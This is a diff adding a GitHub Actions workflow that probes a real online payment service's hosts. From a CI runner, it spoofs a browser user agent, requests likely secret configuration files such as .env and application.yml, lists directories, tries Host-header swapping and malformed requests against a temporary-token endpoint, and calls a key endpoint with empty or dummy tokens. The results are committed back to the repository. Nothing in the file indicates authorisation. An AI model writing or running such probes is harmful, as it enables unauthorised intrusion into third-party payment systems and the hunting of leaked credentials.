@@ -1,0 +1,57 @@
+name: p
+on: [push, workflow_dispatch]
+permissions:
+  contents: write
+jobs:
+  q:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: probe
+        run: |
+          mkdir -p outd
+          echo start > outd/log.txt
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36'
+          g(){ lbl=$1; url=$2
+            code=$(curl -sS -m 18 -A "$UA" -o "outd/$lbl.body" -D "outd/$lbl.hdr" -w '%{http_code} %{size_download} %{content_type}' "$url" 2>/dev/null || echo FAIL)
+            echo "G $lbl -> $code" >> outd/log.txt
+          }
+          AS='https://pay.coupang.com/resources/20261207125033/dist-v2/gpayment'
+          for f in config.js config.json env.js env.json runtime.js runtime-config.js application.yml application.properties appsettings.json settings.json manifest.webmanifest version.json index.html .env env-config.js; do
+            g "cfg_$(echo $f|tr '.' '_')" "$AS/$f"
+          done
+          g dirroot 'https://pay.coupang.com/resources/20261207125033/dist-v2/'
+          g dirgpayment 'https://pay.coupang.com/resources/20261207125033/dist-v2/gpayment/'
+          # host swap on token POST
+          for host in pay.tw.coupang.com pay.coupang.com; do
+            for hp in pay.tw.coupang.com pay.coupang.com; do
+              lbl="hs_$(echo $host|cut -d. -f1)_$(echo $hp|cut -d. -f1)"
+              code=$(curl -sS -m 18 -A "$UA" -X POST -H "Host: $hp" -H 'Content-Type: application/json' -H 'X-Requested-With: XMLHttpRequest' -d '{"pgType":"CYBERSOURCE"}' -o "outd/$lbl.body" -D "outd/$lbl.hdr" -w '%{http_code} %{size_download}' "https://$host/api/coupay/auth-temporary-token" 2>/dev/null || echo FAIL)
+              al=$(grep -i '^allow:' "outd/$lbl.hdr" 2>/dev/null|tr -d '\r')
+              echo "HS $host Host=$hp -> $code $al" >> outd/log.txt
+            done
+          done
+          # GET with body
+          for h in pay.tw.coupang.com pay.coupang.com; do
+            printf '%s' '{"pgType":"CYBERSOURCE","currency":"KRW","amount":0}' | curl -sS -m 18 -A "$UA" -X GET -H 'Content-Type: application/json' -H 'X-Requested-With: XMLHttpRequest' --data-binary @- -o "outd/getbody_$(echo $h|cut -d. -f1).body" -D "outd/getbody_$(echo $h|cut -d. -f1).hdr" -w "GETBODY $h -> %{http_code} %{size_download}\n" "https://$h/api/coupay/auth-temporary-token" 2>/dev/null >> outd/log.txt
+            head -c 100 "outd/getbody_$(echo $h|cut -d. -f1).body" >> outd/log.txt; echo >> outd/log.txt
+          done
+          # POST with cache-buster + cache headers
+          for h in pay.tw.coupang.com pay.coupang.com; do
+            code=$(curl -sS -m 18 -A "$UA" -X POST -H 'Content-Type: application/json' -H 'Cache-Control: no-cache' -H 'Pragma: no-cache' -H 'X-Requested-With: XMLHttpRequest' -d '{"pgType":"CYBERSOURCE"}' -o "outd/cb_$(echo $h|cut -d. -f1).body" -w '%{http_code} %{size_download}' "https://$h/api/coupay/auth-temporary-token?cb=$RANDOM" 2>/dev/null || echo FAIL)
+            echo "CB $h -> $code" >> outd/log.txt
+          done
+          # rsa public-key without/dummy token
+          for h in pay.tw.coupang.com pay.coupang.com; do
+            for tok in '' 'x'; do
+              code=$(curl -sS -m 15 -A "$UA" -H "X-LIGHTSPEED-ACCESS-TOKEN: $tok" -o "outd/rsa_$(echo $h|cut -d. -f1)_$tok.body" -w '%{http_code} %{size_download}' "https://$h/api/rsa/public-key" 2>/dev/null)
+              echo "RSA $h tok[$tok] -> $code $(head -c 80 outd/rsa_$(echo $h|cut -d. -f1)_$tok.body)" >> outd/log.txt
+            done
+          done
+          for f in outd/cfg_*.body outd/dir*.body; do echo "== $f"; head -c 100 "$f"; echo; done >> outd/log.txt 2>/dev/null
+      - name: commit
+        if: always()
+        run: |
+          git config user.email a@b.c; git config user.name relay
+          git add -A; git commit -m "probed ${GITHUB_RUN_ID}" || true
+          for i in 1 2 3 4 5; do git pull --rebase --autostash origin ${GITHUB_REF_NAME} && git push origin HEAD:${GITHUB_REF_NAME} && break || sleep 4; done || true
